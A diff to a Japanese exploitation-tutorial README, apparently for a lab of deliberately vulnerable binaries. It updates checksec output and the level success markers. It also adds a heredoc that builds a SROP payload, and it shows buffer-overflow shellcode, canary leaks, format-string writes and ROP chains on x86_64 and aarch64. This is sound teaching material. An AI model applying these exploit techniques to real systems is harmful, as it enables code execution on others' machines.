@@ -242,6 +242,7 @@ while (scanf("%255s", buf) == 1) {
 $ checksec --file=./hello
 RELRO           STACK CANARY      NX            PIE
 Full RELRO      Canary found      NX enabled    PIE enabled      # さらに ASLR も有効
+# ↑ 見たい4列だけ抜いた簡略表示。checksec 2.6.0 は実際には12列を出す（§4 の実出力を参照）
 
 # 巨大入力を与えると、カナリアが検知して止まる
 $ python3 -c 'print("A" * 5000)' | ./hello
@@ -448,8 +449,8 @@ $ make x64
 built: hello hello_vuln hello_vuln_aslr ...
 
 $ checksec --file=./x64/hello_vuln
-RELRO         STACK CANARY      NX            PIE
-Partial RELRO No canary found   NX disabled   No PIE
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH	Symbols		FORTIFY	Fortified	Fortifiable	FILE
+Partial RELRO   No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   35 Symbols	  No	0		0		./x64/hello_vuln
 ```
 
 **カナリア無し / NX 無効（スタックが実行可能）/ PIE 無効（アドレス固定）**。これなら「スタックにシェルコードを置いて実行」が素直に成立します。
@@ -498,7 +499,7 @@ NX が無効なので、buf に置いたシェルコードを実行できます�
 
 ペイロードの組み立て:
 
-```
+```text
 オフセット:  0                264         272
             ┌────────────────┬───────────┬──────────────────┐
 ペイロード:  │   'A' × 264    │  jmp rsp  │   シェルコード     │
@@ -508,7 +509,7 @@ NX が無効なので、buf に置いたシェルコードを実行できます�
 
 実行の流れ（RSP の動き）:
 
-```
+```text
 (1) main の ret 直前   ...│ jmp rsp │ shellcode │   RSP は jmp rsp の位置を指す
 (2) ret を実行         RIP = jmp rsp,  RSP が 8 バイト進んで shellcode の先頭を指す
                        ...│ jmp rsp │ shellcode │
@@ -520,7 +521,7 @@ NX が無効なので、buf に置いたシェルコードを実行できます�
 
 #### ③ `levels_x64/lv01_shellcode.py` で `/bin/sh` を起動
 
-[`levels_x64/lv01_shellcode.py`](./levels_x64/lv01_shellcode.py) が組み立てを全部やってくれます（要点）。
+[`levels_x64/lv01_shellcode.py`](./levels_x64/lv01_shellcode.py) が組み立てを全部やってくれます。下は**要点だけ抜いた抜粋**で、そのまま貼っても動きません（`from .common import *` が `ELF` / `flat` / `asm` / `shellcraft` / `find_jmp_rsp` を供給していて、`find_jmp_rsp` はこの段階の内部ヘルパ）。実行は `./exploit_x64.py --level Lv1` です。
 
 ```python
 io = process("./x64/hello_vuln", aslr=False)   # レベル1は検証簡略化のため ASLR 無効
@@ -662,7 +663,7 @@ $ ./exploit_x64.py --level Lv3
 **壁1：カナリアが検知して abort**。`buf` からリターンアドレスまで 280 バイト、間にカナリア（264 バイト目、最下位バイトは常に `0x00`）。
 必ずカナリアを壊すので `__stack_chk_fail` で落ちます。
 
-```console
+```text
 $ ./exploit_x64.py --level Lv4
 [1] 400 バイト入力の結果:
     stderr : *** stack smashing detected ***: terminated
@@ -974,7 +975,7 @@ PIE_PARTIAL_LV18
 題材は `hello_fmt_fortify`（`hello_fmt` と同じソースを `-O1 -D_FORTIFY_SOURCE=2` でビルド）。**FORTIFY は -O1 以上でしか効かない**（`-O0` では `printf` が `_chk` 系に置き換わらない）ので、この題材だけ `-O1` にしてある。それ以外の緩和策（full RELRO / canary / NX / PIE）はレベル5と同じ。つまりこの対照の違いは FORTIFY だけ。
 
 ```console
-$ python3 exploit_x64.py --level=Lv22
+$ /usr/bin/python3 exploit_x64.py --level=Lv22
 1) 素の %p 連打: rc=0 canary=b'0x…00' → 通る      ← canary まで取れる
 FORTIFY_LEAK_PLAIN_OK
 2) 位置指定 %39$p: rc=-6 → 止まった                ← *** invalid %N$ use detected ***
@@ -1093,7 +1094,7 @@ $ make aarch64                      # hello_aarch64 をビルド（x86_64 ホス
 $ /usr/bin/python3 exploit_aarch64.py --level Lv1
 uid=1001(takano32) ...
 aarch64
-PWNED_AARCH64
+PWNED_AARCH64_LV1
 ```
 
 ### 5.1. `main` 単体では取れない
@@ -1143,7 +1144,7 @@ RESULT: Lv4 PASS
 $ /usr/bin/python3 exploit_aarch64.py --level 5
 [+] canary=0x321f9b48bb3b9500 pie=0xc4eeb1500000 win=0xc4eeb1501084 (attempt 1)
 uid=1001(takano32) ...
-PWNED_AARCH64
+PWNED_AARCH64_LV5
 ```
 
 - カナリアは `%41$p`（`buf+256`）、戻り先は `%43$p`（`buf+272` = `main+0xc`）。`%42$p` は x29
@@ -1179,7 +1180,7 @@ PIE ベースはページ境界なので、オフセットの下位 2 バイト�
 3. 257 バイトを `0x00` 終端で送って canary の LSB を戻す（カナリアは正規化される）
 4. canary を保ったまま x30 を `gadget_exec_cmd` に差し替える → `execve`
 
-`read()` は空白文字の制約が無いので、`scanf("%s")` 版のようにアドレスの引き直しは要らない。実測は1回目で決まり、`py=0xc21479f70000` から `PWNED_AARCH64` が出て exit 0。Lv6 も x86_64 版と同じく「リークして乗っ取る」段階として成立する。
+`read()` は空白文字の制約が無いので、`scanf("%s")` 版のようにアドレスの引き直しは要らない。実測は1回目で決まり、`py=0xc21479f70000` から `PWNED_AARCH64_LV6` が出て exit 0。Lv6 も x86_64 版と同じく「リークして乗っ取る」段階として成立する。
 
 ### 5.10. Lv7: ret2win（`win()` を戻り先にするだけ）
 
@@ -1228,7 +1229,7 @@ $ /usr/bin/python3 exploit_aarch64.py --level 10
 [+] canary=001505e207f96657 pie=0xb9a224280000 libc=0xfc08d7670000 buf=0xffffef7e97a8 (attempt 1)
 uid=1001(takano32) ...
 aarch64
-PWNED_LIBC_AARCH64
+PWNED_LIBC_AARCH64_LV10
 ```
 
 実際に libc ベースが `/proc/<pid>/maps` の実測値と一致した（`0xfc08d7670000`）。ここで2つ、aarch64 固有の話が出る。
@@ -1305,7 +1306,7 @@ $ /usr/bin/python3 exploit_aarch64.py --level 11
 [*] chain = 336 バイト / ガジェット 0x400790 0x4007a0 0x4007a8 0x4007b0 0x4007b8
 uid=1001(takano32) ...
 aarch64
-PWNED_ROP_AARCH64
+PWNED_ROP_AARCH64_LV11
 ```
 
 **aarch64 の ROP は x86 と形が違う。** `ret` は `x30` に飛ぶので、各ガジェットは「設定したいレジスタ」と「次に飛ぶ先（x30）」の 2 ワードをスタックから取る形になる。`ldp x0, x30, [sp], #16 ; ret` を並べるだけで、x86 の `pop rdi ; ret` を並べるのと同じことができるが、x30 を更新し忘れると1個目で止まる。チェーンはこうなる。
@@ -1324,7 +1325,7 @@ Lv5 はリークだけだった。こちらは書く側で、`%hn` を使って�
 $ /usr/bin/python3 exploit_aarch64.py --level 12
 [+] buf=0xffffe7a0c708 pie=0xb1dda6df0000 tgt=0xb1dda6df10c4 fmt=b'%4292c%17$hn%38427c%18$hn%2814c%19$hn' (attempt 1)
 uid=1001(takano32) ...
-PWNED_AARCH64
+PWNED_AARCH64_LV12 OK
 ```
 
 - `%42$p` が x29、`%43$p` が戻り先。**buf = x29 - 280**（gdb で確認）
@@ -1359,7 +1360,7 @@ $ /usr/bin/python3 exploit_aarch64.py --level 14
 [+] pie=0xb27ed4ab0000 sp=0xffffcb3bbc70 frame=4680 バイト (attempt 1)
 uid=1001(takano32) ...
 aarch64
-PWNED_ROP_AARCH64
+PWNED_ROP_AARCH64_LV14 OK
 ```
 
 ここは2箇所で詰まったので、確定した配置を残しておく。
@@ -1421,7 +1422,7 @@ $ /usr/bin/python3 exploit_aarch64.py --level 16
 [*] stage = 0x4204c0
 uid=1001(takano32) ...
 aarch64
-PWNED_ROP_AARCH64
+PWNED_ROP_AARCH64_LV16
 ```
 
 x86 の `leave; ret`（`mov rsp, rbp`）に近いが、aarch64 は `ldp x29, x30, [sp], #N` で FP と戻り先を同時に復元するので、**壊す場所が1フレーム手前になる**。`vuln` の保存 x29 ではなく `middle` の保存 x29 を狙う、という差分がそのまま出る。
@@ -2017,8 +2018,10 @@ PASS=20 FAIL=0 SKIP=1
 
 ```console
 $ /usr/bin/python3 exploit_x64.py --level Lv17      # mprotect で NX を外す（Lv1 の代替）
-$ /usr/bin/python3 exploit_x64.py --level Lv14      # SROP（exit(42) で判定）
 PWNED_MPROTECT_X64
+
+$ /usr/bin/python3 exploit_x64.py --level Lv14      # SROP（exit(42) で判定）
+SROP_EXIT_42
 ```
 
 ### D.2 x64 ホストで aarch64 を動かす（逆向き）
@@ -2198,6 +2201,15 @@ A*264 | pop rax | 15 | syscall ; ret | sigframe
 **1. `cs`/`ss` を入れないと qemu 本体が落ちる。** pwntools の `SigreturnFrame` は `cs`/`ss` を 0 のままにするので、自分でバイトを置く（`0x33` / `0x2b`）。0 のままだと `restore_sigcontext()` → `cpu_x86_load_seg(R_SS, 3)` → `helper_load_seg()` が `#GP`(13) を上げ、`cpu_loop_exit_restore()` が syscall ハンドラの途中で longjmp して `g_assert(cpu == current_cpu)` に当たる。
 
 ```
+$ /usr/bin/python3 - <<'EOF'      # payload を作る（264 バイトのあとに frame を置く）
+from levels_x64.lv14_srop import build_frame, find_gadgets
+from levels_x64.common import flat_arch, p64, binary
+from pwn import ELF
+elf = ELF(binary("hello_srop"), checksec=False)
+pop_rax, syscall = find_gadgets(elf)
+frame = build_frame(syscall)
+open("payload","wb").write(flat_arch(b"A"*264, p64(pop_rax), p64(15), p64(syscall), frame[8:]))
+EOF
 $ qemu-x86_64 -L /usr/x86_64-linux-gnu ./x64/hello_srop < payload   # cs=0, ss=0 のフレーム
 # ↑ `-L` を忘れると libc が見つからず rc=255 で、主眼の assertion に届かない（実測）
 ERROR:accel/tcg/cpu-exec.c:515:cpu_exec_longjmp_cleanup:
